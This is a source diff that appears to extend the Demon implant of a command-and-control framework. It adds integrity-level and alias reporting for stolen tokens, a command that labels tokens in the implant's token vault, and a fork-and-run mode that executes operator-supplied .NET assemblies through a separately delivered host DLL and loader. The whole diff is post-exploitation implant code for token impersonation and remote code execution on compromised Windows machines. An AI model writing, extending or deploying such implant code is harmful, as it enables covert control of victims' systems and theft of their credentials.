@@ -9,6 +9,7 @@
 #include <core/SleepObf.h>
 #include <core/Download.h>
 #include <core/Dotnet.h>
+#include <core/DotnetFork.h>
 #include <core/Kerberos.h>
 #include <core/CoffeeLdr.h>
 #include <inject/Inject.h>
@@ -1467,6 +1468,8 @@ VOID CommandToken( PPARSER Parser )
                     PackageAddInt32( Package, TokenList->dwProcessID );
                     PackageAddInt32( Package, TokenList->Type );
                     PackageAddInt32( Package, Instance->Tokens.Impersonate && Instance->Tokens.Token->Handle == TokenList->Handle );
+                    PackageAddInt32( Package, TokenList->IntegrityLevel );
+                    PackageAddWString( Package, TokenList->Alias ? TokenList->Alias : L"" );
 
                     TokenList = TokenList->NextToken;
                 }
@@ -1669,6 +1672,19 @@ VOID CommandToken( PPARSER Parser )
             break;
         }
 
+        case DEMON_COMMAND_TOKEN_LABEL: PUTS( "Token::Label" )
+        {
+            DWORD  tokenId = ( DWORD ) ParserGetInt32( Parser );
+            BUFFER label   = { 0 };
+
+            label.Buffer = ParserGetWString( Parser, &label.Length );
+            PackageAddInt32( Package, TokenVaultSetLabel( tokenId, label.Buffer ) ? TRUE : FALSE );
+            PackageAddInt32( Package, tokenId );
+            if ( label.Buffer )
+                PackageAddWString( Package, label.Buffer );
+            break;
+        }
+
         case DEMON_COMMAND_TOKEN_FIND_TOKENS: PUTS( "Token::Find" )
         {
             PUSER_TOKEN_DATA TokenList    = NULL;
@@ -1776,7 +1792,49 @@ VOID CommandAssemblyInlineExecute( PPARSER Parser )
             AssemblyData.Length,                   AssemblyData.Buffer
         )
 
-        if ( ! DotnetExecute( AssemblyData, AssemblyArgs ) )
+        ULONG32 Fork        = 0;
+        ULONG32 HostFileID  = 0;
+        BUFFER  HostDllLdr  = { 0 };
+        BOOL    Ok          = FALSE;
+
+        if ( Parser->Length >= sizeof( UINT32 ) )
+            Fork = ParserGetInt32( Parser );
+
+        if ( Fork )
+        {
+            HostFileID = ParserGetInt32( Parser );
+            HostDllLdr.Buffer = ParserGetString( Parser, &HostDllLdr.Length );
+
+            PMEM_FILE HostFile = GetMemFile( HostFileID );
+            BUFFER    HostDll  = { 0 };
+
+            if ( HostFile && HostFile->IsCompleted )
+            {
+                HostDll.Buffer = HostFile->Data;
+                HostDll.Length = HostFile->Size;
+            }
+
+            if ( HostDll.Buffer && HostDllLdr.Buffer )
+            {
+                Ok = DotnetExecuteFork(
+                    Instance->Dotnet->PipeName,
+                    Instance->Dotnet->AppDomainName,
+                    Instance->Dotnet->NetVersion,
+                    AssemblyData,
+                    AssemblyArgs,
+                    HostDll.Buffer,
+                    HostDll.Length,
+                    HostDllLdr.Buffer,
+                    HostDllLdr.Length
+                );
+            }
+        }
+        else
+        {
+            Ok = DotnetExecute( AssemblyData, AssemblyArgs );
+        }
+
+        if ( ! Ok )
         {
             PPACKAGE Package = PackageCreate( DEMON_COMMAND_ASSEMBLY_INLINE_EXECUTE );
             PackageAddInt32( Package, DOTNET_INFO_FAILED );
